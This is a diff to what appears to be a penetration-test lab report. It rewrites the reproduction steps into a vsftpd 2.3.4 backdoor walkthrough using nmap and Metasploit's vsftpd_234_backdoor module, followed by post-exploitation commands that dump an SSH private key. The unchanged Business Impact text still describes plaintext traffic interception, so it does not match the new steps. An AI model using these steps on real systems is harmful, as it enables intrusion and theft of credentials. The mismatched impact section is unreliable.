@@ -54,14 +54,52 @@ The machine uses an outdated version of the vsftpd (Very Secure FTP Daemon) serv
 
 ### `$ Reproduction Steps:`
 
-1. Perform a **Port, Service & Version** scan using Nmap to identify open ports and services on the target machine.
+1. **Reconnaissance:** Perform a **Service & Version** scan using Nmap to identify open ports and services on the target machine.
    ```bash
-   nmap -sV <Target Machine IP> -T4
-   ```
-3. Configure Burp Suite as an intercepting proxy and set the browser to route traffic through it (127.0.0.1:8080, or your configured listener port).
-4. On the login form, submit a request with test credentials and capture the resulting HTTP POST request in Burp's Proxy/HTTP history tab at the endpoint: '/api/auth/login'.
-5. In the captured request, inspect the request body and confirm the email and password parameters are present in plaintext, with no TLS encryption applied to the request or response.
+   Terminal Commands:
+   
+   i. nmap -sV <Target Machine IP> -T4
 
+   Notes:
+   
+   - Observe that the Nmap scan provides an array of open ports and running services, along with the service versions.
+   - Note that FTP (File Transfer Protocol) port 21 is open and running the outdated vsftpd-version 2.3.4
+   ```
+2. **Weaponisation:** Launch Metasploit Framework and find the `vsftpd_234_backdoor` exploit.
+   ```bash
+   Terminal Commands:
+   
+   i.   msfconsole
+   ii.  search vsftpd
+
+   Notes:
+   
+   - Note the publicly available Backdoor Command Execution Exploit for vsftpd 2.3.4
+   ```
+3. **Exploitation:** Use the available `vsftpd_234_backdoor` module, and set the necessary parameters for execution, execute the exploit.
+    ```bash
+   Terminal Commands:
+   
+   i.    use 1
+   ii.   set RHOSTS <Target Machine IP>
+   iii.  set LHOST <Attacker Machine IP>
+   iv.   run
+
+   Notes:
+   
+   - Observe that the backdoor exploit triggers the vulnerability in vsftpd that creates a session for the attacker and grants shell access, allowing for command execution on the target machine.
+   ```
+4. **Post Exploitation:** Use the available reverse shell to navigate the machine file system, find and enumerate sensitive user or system data.
+    ```bash
+   Terminal Commands:
+   
+   i.    ls
+   ii.   pwd
+   iii.  cd /home/msfadmin 
+   iv.   ls .ssh
+   v.    cat .ssh/id_rsa         (Dump ssh private key)
+   ```
+    
 **Business Impact:**
 An attacker could passively intercept and capture any sensitive data, including user credentials, payment card data (PAN, CVV), session tokens, and personal information transmitted between users and the application. In a real-world scenario, this exposes the organization to account takeover, data breaches, and regulatory non-compliance.
 
